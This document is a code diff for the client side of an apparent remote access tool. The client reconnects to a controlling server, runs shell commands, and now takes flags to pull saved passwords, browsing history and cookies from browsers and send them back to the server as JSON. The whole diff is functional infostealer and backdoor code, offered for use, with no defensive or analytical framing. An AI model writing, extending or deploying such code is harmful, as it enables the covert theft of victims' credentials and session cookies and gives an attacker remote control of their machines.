@@ -7,8 +7,10 @@ import sys
 import time
 from typing import Literal, Tuple
 
+from ..config.settings import settings
 from ..payloads import BrowserPasswordExtractor
 from ..utils import APP_COMMANDS, CLIENT_COMMANDS, SERVER_COMMANDS, UNIVERSAL_COMMANDS
+from ..utils.browser_args import parse_browser_command
 from ..utils.commands import CommandID
 from .logger import log
 from .pty_bridge import PtyBridge
@@ -84,7 +86,7 @@ class Client(TCPBase):
             except OSError:
                 pass
 
-            time.sleep(5)
+            time.sleep(settings.reconnect_interval)
 
         if not self.no_stdout:
             log("Client terminated.", severity="info")
@@ -190,7 +192,7 @@ class Client(TCPBase):
         elif lc.startswith(CommandID.CD + " "):
             path = command[len(CommandID.CD) + 1 :].strip()
             try:
-                os.chdir(os.path.realpath(path))
+                os.chdir(os.path.realpath(os.path.expanduser(path)))
                 self.send(os.getcwd())
             except Exception as e:
                 self.send(f"{e}", status="error")
@@ -214,11 +216,43 @@ class Client(TCPBase):
             )
             self.execute_shell(shell_cmd, send=True)
 
-        elif command == CommandID.GET_PASSWORDS:
-            password_extractor = BrowserPasswordExtractor()
-            output = password_extractor.extract_all()
-            self._log(f"Extracted {len(output)} password entries", severity="info")
-            self.send(json.dumps(output))
+        elif command.split(" ", 1)[0] in (
+            CommandID.GET_PASSWORDS,
+            CommandID.GET_HISTORY,
+            CommandID.GET_COOKIES,
+            CommandID.GET_BROWSER_ALL,
+        ):
+            try:
+                options = parse_browser_command(command)
+            except ValueError as e:
+                self.send(f"Invalid command flags: {e}", status="error")
+                return
+
+            extractor = BrowserPasswordExtractor()
+            browsers = options.browsers or None
+            additional_paths = options.additional_paths or None
+
+            if options.base_command == CommandID.GET_PASSWORDS:
+                output = extractor.extract_passwords(
+                    browsers=browsers, additional_paths=additional_paths
+                )
+                self._log("Extracted password entries", severity="info")
+                self.send(json.dumps(output))
+            elif options.base_command == CommandID.GET_HISTORY:
+                output = extractor.extract_history(
+                    browsers=browsers, additional_paths=additional_paths
+                )
+                self.send(json.dumps(output))
+            elif options.base_command == CommandID.GET_COOKIES:
+                output = extractor.extract_cookies(
+                    browsers=browsers, additional_paths=additional_paths
+                )
+                self.send(json.dumps(output))
+            elif options.base_command == CommandID.GET_BROWSER_ALL:
+                all_output = extractor.extract_all(
+                    browsers=browsers, additional_paths=additional_paths
+                )
+                self.send(json.dumps(all_output))
 
     def _handle_universal_commands(self, command: str) -> None:
         if command.lower() == CommandID.EXIT:
